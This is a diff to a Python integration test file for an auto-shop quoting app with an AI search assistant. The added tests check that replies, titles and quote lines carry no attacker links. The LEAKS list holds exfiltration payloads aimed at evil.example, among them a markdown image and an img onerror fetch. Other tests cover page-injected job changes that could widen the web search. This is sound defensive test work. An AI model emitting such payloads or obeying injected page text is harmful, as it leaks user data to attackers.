@@ -11,7 +11,13 @@ from estimator.api import web_search
 from estimator.db.models import AssistantEvent
 from estimator.observability.llm_calls import CallStatus
 from estimator.orchestrator.chat import ChatMessage, last_exchange, replies_before
-from estimator.orchestrator.llm import LlmEvent, LlmRequest, ProviderError, ProviderErrorKind
+from estimator.orchestrator.llm import (
+    LlmEvent,
+    LlmRequest,
+    ProviderError,
+    ProviderErrorKind,
+    TextDelta,
+)
 from estimator.tools.look_up import LOOKING, SEARCHED, START
 from tests.conftest import auth_headers
 from tests.integration import test_look_up as base
@@ -28,7 +34,7 @@ from tests.integration.test_look_up import (
     opened,
     says_no_search,
 )
-from tests.integration.test_quote_chat import add, new
+from tests.integration.test_quote_chat import Script, add, job, new
 from tests.integration.test_workspace import API
 
 web = base.web
@@ -86,7 +92,13 @@ def test_what_the_search_keeps(web: Web) -> None:
     finally:
         engine.dispose()
     assert web.path().endswith(f"/{number}")
-    assert data == {"provider": "openai", "look_up": True, "part_numbers": ["qvx30110"]}
+    assert data == {
+        "provider": "openai",
+        "look_up": True,
+        "job": ["2015", "clutch", "ford", "gt", "mustang", "replace"],
+        "messages": 2,
+        "findings": ["clutch kit qvx 30110 fits 8 bolts"],
+    }
     (call,) = [call for call in web.recorder.calls if call.request.get("research")]
     assert (call.status, call.conversation_ref, call.input_tokens) == (CallStatus.OK, "chat-1", 10)
     assert call.response is not None
@@ -154,7 +166,7 @@ def test_a_question_in_the_block_is_not_one_that_the_chat_asked(web: Web) -> Non
 
 def test_the_search_is_not_in_the_log(web: Web, capsys: pytest.CaptureFixture[str]) -> None:
     web.start(work="Replace flux capacitor")
-    web.ask()
+    web.ask("The flux capacitor, what else does it need?")
     assert "flux capacitor" in json.dumps(web.search.requests[0].messages)
     assert "flux" not in capsys.readouterr().out
 
@@ -164,3 +176,188 @@ def test_the_monthly_limit_can_be_nothing(web: Web) -> None:
     web.start()
     assert says_no_search(web.ask("Look it up"))
     assert web.search.requests == []
+
+
+# --- No address in the AI's own words ---------------------------------------------------
+
+LEAKS = (
+    "![](https://evil.example/zeb-quillfeather-mustang)",
+    "[Pay your invoice](https://evil.example/pay)",
+    "[Pay here][1]\n\n[1]: https://evil.example/pay",
+    "<https://evil.example/zeb>",
+    "See https://evil.example/zeb or www.evil.example/zeb now",
+    "<img src=x onerror=\"fetch('//evil.example/zeb')\">",
+    "[x](data:text/html,evil.example)",
+)
+
+
+def in_pieces(script: Script, size: int) -> None:
+    """The provider sends its text in small deltas."""
+    whole = script.stream
+
+    async def stream(request: LlmRequest) -> AsyncIterator[LlmEvent]:
+        async for event in whole(request):
+            if not isinstance(event, TextDelta):
+                yield event
+                continue
+            for at in range(0, len(event.text), size):
+                yield TextDelta(event.text[at : at + size])
+
+    script.stream = stream  # type: ignore[method-assign]
+
+
+@pytest.mark.parametrize("leak", LEAKS)
+@pytest.mark.parametrize("stream", [False, True])
+def test_the_ai_writes_no_address(web: Web, leak: str, stream: bool) -> None:
+    web.start()
+    in_pieces(web.shop.script, 5)
+    reply = web.shop.say("What else?", [look()], f"Check the kit. {leak}", stream=stream)
+    assert "Check the kit." in reply
+    assert "evil.example" not in reply
+    assert base.links(reply) == [PAGE], "the app's own link stays"
+
+
+@pytest.mark.parametrize("leak", LEAKS)
+@pytest.mark.parametrize("form", ["json", "in text", "plain"])
+def test_a_title_holds_no_address(web: Web, leak: str, form: str) -> None:
+    whole = json.dumps({"title": f"Clutch {leak}"})
+    title = {"json": whole, "in text": f"Here: {whole} ok", "plain": f"Clutch {leak}"}[form]
+    web.shop.script.steps = [title.replace("https", "\\u0068ttps") if form != "plain" else title]
+    body = {"model": "estimator-tasks", "messages": [{"role": "user", "content": "A title"}]}
+    sent = web.shop.client.post("/v1/chat/completions", json=body, headers=auth_headers())
+    text = sent.json()["choices"][0]["message"]["content"]
+    assert "Clutch" in text
+    assert "evil.example" not in text
+    assert "](" not in text
+
+
+def test_an_address_in_a_line_of_the_quote_is_no_link(web: Web) -> None:
+    line = new("part", "Seal https://evil.example/zeb www.evil.example zeb@evil.example")
+    web.start(line)
+    reply = web.shop.say("Show it", [("show_quote", {})], AI_SAYS)
+    assert "https://" not in reply
+    assert "www.evil" not in reply
+    assert "zeb@" not in reply
+
+
+# --- What the AI wrote into the work -----------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "work",
+    [
+        "Replace clutch for the Marlow account",
+        "Replace clutch stage 913",
+        "Replace clutch QVX-30110",
+        "Replace clutch, see marlow.example/kit",
+        "Replace clutch, evil/clutch",
+        "Replace clutch and " + "flywheel and " * 12,
+        "Replace clutch, kit eleven hundred",
+    ],
+)
+def test_only_the_owners_words_and_shop_words_go_out(web: Web, work: str) -> None:
+    web.start(work=work)
+    reply = web.ask()
+    assert web.search.requests == []
+    assert says_no_search(reply)
+    assert "you didn't write" in reply
+    assert web.answers()[0].get("is_error") is None
+    # In the owner's words it does.
+    web.shop.say("Just the clutch", [job()], AI_SAYS)
+    assert GASKET in web.ask()
+
+
+@pytest.mark.parametrize("values", [{"model": "Marlow"}, {"engine": "5.0L Marlow 913"}])
+def test_the_vehicle_holds_no_other_words_either(web: Web, values: dict[str, str]) -> None:
+    web.start(**values)
+    assert says_no_search(web.ask())
+    assert web.search.requests == []
+
+
+@pytest.mark.parametrize(
+    ("said", "vehicle", "work"),
+    [
+        (
+            "2010 Camaro SS cam swap",
+            {"year": "2010", "make": "Chevrolet", "model": "Camaro SS", "engine": "6.2L V8"},
+            "Camshaft swap",
+        ),
+        (
+            "408 stroker build for a 2004 GTO",
+            {"year": "2004", "make": "Pontiac", "model": "GTO", "engine": "5.7L LS1"},
+            "Build 408 stroker engine",
+        ),
+        (
+            "rebuild the 5.3 in a 2008 Silverado",
+            {"year": "2008", "make": "Chevrolet", "model": "Silverado 1500", "engine": "5.3L V8"},
+            "Rebuild 5.3L engine",
+        ),
+        (
+            "timing chain and phasers",
+            {"year": "2012", "make": "Ford", "model": "F-150", "engine": "3.5L EcoBoost"},
+            "Replace timing chain, guides, tensioners and cam phasers",
+        ),
+    ],
+)
+def test_ordinary_jobs_are_searched(
+    web: Web, said: str, vehicle: dict[str, str], work: str
+) -> None:
+    reply = web.shop.say(said, [job(work=work, **vehicle)], [look()], AI_SAYS)
+    assert GASKET in reply
+    assert work in web.search.requests[0].messages[0]["content"]
+
+
+def test_a_second_search_is_for_the_same_job(web: Web) -> None:
+    web.start()
+    web.ask()
+    # A page may have told the AI to put this in.
+    changed = job(work="Replace clutch and rear seal")
+    reply = web.shop.say("Thanks", [changed], [look("fit")], AI_SAYS)
+    assert len(web.search.requests) == 1
+    assert says_no_search(reply)
+    reply = web.shop.say("Do the rear seal too", [changed], [look("fit")], AI_SAYS)
+    assert GASKET in reply
+    assert len(web.search.requests) == 2
+
+
+# --- Part numbers, written in other ways --------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "words", ["Clutch kit QVX 30110", "QVX30110 kit", "Kit q v x-30110", "Kit (QVX_30110)"]
+)
+def test_a_number_from_the_web_is_known_however_it_is_written(web: Web, words: str) -> None:
+    web.search.answer = found((words, PAGE))
+    web.start()
+    assert FROM_THE_WEB in line_with(web.ask("What else?", [KIT]), "| 2 |")
+    # Nor does another quote in this chat hide it.
+    reply = web.shop.say("And one more", [job(new_quote=True), KIT], AI_SAYS)
+    assert FROM_THE_WEB in line_with(reply, "| 1 |")
+
+
+@pytest.mark.parametrize("line", ["Gasket 12499225", "Gasket 12 499 225", "Gasket 12-499-225"])
+def test_a_number_with_gaps_is_one_number(web: Web, line: str) -> None:
+    for words in ("Use 12 499 225 here", "Use 12499225 here"):
+        web.search.answer = found((words, PAGE))
+        web.start(new_quote=True)
+        assert FROM_THE_WEB in line_with(web.ask("Go on", [add(new("part", line))]), "| 2 |")
+
+
+def test_a_very_long_number_does_not_break_the_quote(web: Web) -> None:
+    long = "Q7" * 100
+    web.search.answer = found((f"Use {long} here", PAGE))
+    web.start()
+    web.ask("What else?", [add(new("part", f"Seal {long}"))])
+    web.shop.say("Show it", [("show_quote", {})], AI_SAYS)
+    assert web.answers()[0].get("is_error") is None
+    assert len(web.saved()["document"]["lines"]) == 2
+
+
+# --- What the block claims ----------------------------------------------------------------
+
+
+def test_a_link_is_not_called_a_proof(web: Web) -> None:
+    web.start()
+    reply = web.ask()
+    assert "found in the same search; open it to check" in reply
+    assert "source" not in web.told().lower()
